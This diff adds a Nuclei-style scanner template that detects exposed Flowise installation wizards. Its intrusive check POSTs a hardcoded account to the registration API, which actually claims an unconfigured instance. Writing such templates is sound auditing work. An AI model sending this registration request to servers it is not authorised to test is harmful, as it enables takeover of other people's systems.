@@ -1,0 +1,46 @@
+id: flowise-installer
+name: Flowise Installation Wizard - Exposure
+author: pussycat0x
+severity: high
+description: Flowise Installation Wizard is susceptible to the Installation page exposure due to misconfiguration
+tags:
+- misconfig
+- exposure
+- install
+- flowise
+- intrusive
+- vuln
+- ai
+- nuclei
+info:
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  name: voirk
+  password: pjjwm4tQ8YWq
+  randstr: qgzrvxw0lT0lPNUv
+  email: qgzrvxw0lT0lPNUv@LkIsm.com
+requests:
+- method: GET
+  path:
+  - /organization-setup
+  redirects: false
+- raw:
+  - 'POST /api/v1/account/register HTTP/1.1
+
+    Host: {{Host}}
+
+
+    {"user":{"name":"voirk","email":"qgzrvxw0lT0lPNUv@LkIsm.com","type":"pro","credential":"pjjwm4tQ8YWq"}}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body,"voirk","qgzrvxw0lT0lPNUv@LkIsm.com","organization")
+    - status_code == 201
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "Flowise - Build AI Agents, Visually") && (status_code_1 == 200))
